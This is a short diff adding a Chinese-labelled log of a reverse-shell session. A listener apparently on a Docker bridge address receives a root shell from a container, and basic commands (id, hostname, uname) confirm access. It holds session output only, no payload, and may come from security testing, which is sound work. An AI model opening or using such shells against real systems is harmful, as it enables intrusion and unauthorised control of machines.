@@ -1,0 +1,7 @@
+[listener] 监听 172.17.0.1:4466 等待回连 ...
+[+] SHELL 已回连：172.17.0.2:51162
+[cmd] id             -> bash: cannot set terminal process group (1): Inappropriate ioctl for device | bash: no job control in this shell | root@d9f531539f01:/# id | uid=0(root) gid=0(root) groups=0(root)
+[cmd] hostname       -> hostname | d9f531539f01
+[cmd] uname -r       -> uname -r | 6.19.14+kali-amd64
+[cmd] echo SHELL_OK  -> echo SHELL_OK | SHELL_OK
+[listener] 会话结束
